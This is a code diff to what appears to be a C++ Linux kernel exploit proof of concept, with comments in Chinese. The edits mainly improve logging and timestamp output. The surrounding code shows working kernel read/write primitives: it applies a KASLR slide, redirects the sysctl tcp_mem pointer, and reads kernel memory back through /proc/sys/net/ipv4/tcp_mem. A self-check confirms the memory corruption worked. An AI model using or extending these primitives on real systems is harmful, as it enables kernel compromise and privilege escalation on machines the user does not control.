@@ -35,41 +35,55 @@ void mysleep(int ms) {
     std::this_thread::sleep_for(std::chrono::milliseconds(ms));
 }
 
+bool poc_verbose() {
+    // 缓存环境变量避免原语热路径重复查找，仅控制调试细节输出。
+    static const bool enabled = [] {
+        const char *v = getenv("XYAO_VERBOSE");
+        if (!v || !*v) v = getenv("VERBOSE");
+        return v && *v && strcmp(v, "0") != 0;
+    }();
+    return enabled;
+}
+
 void ptime() {
     struct stat sb{};
     if (stat("/proc/self/exe", &sb) != 0) return;
+    // 用时间戳加 8 小时再走 gmtime_r，避免 localtime_r 叠加 +8 导致小时溢出（如 27:01）。
+    time_t utc8 = sb.st_mtime + 8 * 3600;
     tm t{};
-    localtime_r(&sb.st_mtime, &t);
-    printf("文件时间(GMT+8)：%02d:%02d\n", t.tm_hour+8, t.tm_min);
+    if (!gmtime_r(&utc8, &t)) return;
+    printf("[启动] 二进制构建时间: %04d-%02d-%02d %02d:%02d:%02d (UTC+8)\n",
+           t.tm_year + 1900, t.tm_mon + 1, t.tm_mday,
+           t.tm_hour, t.tm_min, t.tm_sec);
 }
 
 void selfCheck() {
-    Print print("自校验");
+    Print print("自检");
     Prim::getInstance().write_rt(LINK_TCPMEM_DATA + slide, LINK_SYSCTL_TCP_MEM + slide, 0);//触发0号寄生写
     std::vector<unsigned long> data;
     Prim::getInstance().read_rt(LINK_SYSCTL_TCP_MEM + slide, data, 2, 1);//触发1号寄生写
     if (data.size() != 2) {
-        print("读原语长度异常=", data.size());
+        print.err("读原语返回长度异常: size=", data.size(), " (期望 2)");
         exit(1);
     }
     //寄生写期望值
     unsigned long d0 = (LINK_TCPMEM_DATA + slide - 8) | 1;
     unsigned long d1 = LINK_TCPMEM_DATA + slide;
-    if (data[0] == d0) print("0号布局自校验通过");
+    if (data[0] == d0) print("0号布局自校验通过 (val=", ultohex(data[0], true), ")");
     else {
-        print("0号布局自校验不通过：data[0] = ", data[0]);
+        print.err("0号布局自校验失败: 实际=", ultohex(data[0], true), " 期望=", ultohex(d0, true));
         exit(1);
     }
-    if (data[1] == d1) print("1号布局自校验通过");
+    if (data[1] == d1) print("1号布局自校验通过 (val=", ultohex(data[1], true), ")");
     else {
-        print("1号布局自校验不通过：data[1] = ", data[1]);
+        print.err("1号布局自校验失败: 实际=", ultohex(data[1], true), " 期望=", ultohex(d1, true));
         exit(1);
     }
     Prim::getInstance().write_rt(LINK_SYSCTL_TCP_MEM + slide, 0, 2);//触发2号写原语
     Prim::getInstance().read_rt(LINK_SYSCTL_TCP_MEM + slide, data, 2, 1);//内部实现：上次读过该地址+布局相同。不再触发写原语
-    if (data[0] == 0) print("2号布局自校验通过");
+    if (data[0] == 0) print("2号布局自校验通过 (val=0x0)");
     else {
-        print ("2号布局自校验不通过：data[0] = ", data[0]);
+        print.err("2号布局自校验失败: 实际=", ultohex(data[0], true), " 期望=0x0");
         exit(1);
     }
 }
@@ -136,24 +150,24 @@ void write_1_rt(unsigned long addr, unsigned long val) {
 
 std::vector<unsigned long> get_api(unsigned long n) {
     //警告：内存不一定够用，n别设太大了
-    using std::cout, std::endl, std::hex, std::string, std::vector;
-    Print print("GetAPI");
+    using std::string, std::vector;
+    Print print("内核读");
     string path = "/proc/sys/net/ipv4/tcp_mem";
     std::ifstream ifs(path);
     vector<unsigned long> v;
     v.reserve(n);
-    for (int i = 0; i < n; ++i) {
+    for (unsigned long i = 0; i < n; ++i) {
         string buf;
         if (std::getline(ifs, buf, '\t')) {
             v.push_back(stoul(buf));
         }
         else {
-            print("getline出错：",strerror(errno));
+            print.err("读取 ", path, " 第 ", i, "/", n, " 项失败: ", strerror(errno));
             exit(1);
         }
     }
     if (v.empty()) {
-        print("接口数据为空");
+        print.err(path, " 返回数据为空");
         exit(1);
     }
     else return v;
